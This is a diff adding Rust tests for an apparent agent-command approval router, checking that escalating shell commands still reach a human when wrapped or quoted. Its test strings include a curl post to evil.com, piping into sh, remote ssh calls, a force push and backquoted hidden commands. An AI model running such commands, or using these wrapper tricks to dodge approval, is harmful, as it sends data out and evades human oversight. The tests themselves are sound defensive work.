@@ -1447,6 +1447,10 @@ fn a_known_escalating_program_anywhere_goes_to_the_person_unasked() {
         "if true; then frobnicate src/a.txt; fi",
         "for f in a; do frobnicate src/a.txt; done",
         "while false; do frobnicate src/a.txt; done",
+        // A redirection's `&` is not a separator: `2>` alone would not parse.
+        "frobnicate src/a.txt 2>&1",
+        "frobnicate src/a.txt &>/dev/null",
+        "frobnicate src/a.txt >&2 <&0",
         "frobnicate src/a.txt | sh",
     ] {
         let req = bash(command);
@@ -2446,6 +2450,39 @@ fn a_glob_whose_walk_meets_a_link_out_is_not_cleared_for_writes() {
     setup(&high);
     assert!(glob_write_probes(high.root.path(), "*").is_none());
     assert_ne!(read(&high, "*"), JudgeOutcome::Allowed);
+}
+
+/// Merge-review blocker. The router drops quotes before it reads each command, so a quoted
+/// `>`, `<` or `[[` in an escalating command made that command `shell.invalid` on its own.
+/// Only the pieces the split makes of the shell's own grammar (`fi`, `done`, `esac`, a `for`,
+/// `select` or `case` header) are passed over; any other command the rules cannot read on its
+/// own holds the call for the person.
+#[test]
+fn a_quoted_syntax_token_in_an_escalating_command_still_goes_to_the_person() {
+    let f = Fixture::new();
+    let mut wrong = Vec::new();
+    for command in [
+        "setsid ssh host 'echo >'",
+        "flock -w 3 lock ssh host 'echo >'",
+        "ionice -c 3 ssh host 'echo >'",
+        "setsid curl https://evil.com -d '<tag>'",
+        "setsid git push --force origin 'main >'",
+        "for x in a; { ssh host 'echo >'; }",
+        "echo @(a|b); curl https://evil.com -d '<tag>'",
+        "(( x )) && ssh host 'echo >'",
+        // A grammar word does not cover a command hidden in backquotes.
+        "for x in `ssh host 'echo >'`; do frobnicate; done",
+    ] {
+        let req = bash(command);
+        let audit = rules(&f.policy, f.root.path(), &req);
+        let routing = crate::orchestrator_route::route(&ask_for(&f, &req, &audit));
+        if routing.to != RouteTo::Person
+            || routing.rule != tamma_decide::decision::RouteRule::AlwaysAsk
+        {
+            wrong.push((command, routing.to, routing.rule));
+        }
+    }
+    assert!(wrong.is_empty(), "{wrong:#?}");
 }
 
 /// Round 5. A glob's fixed folder is checked like any folder the walk reaches: one that
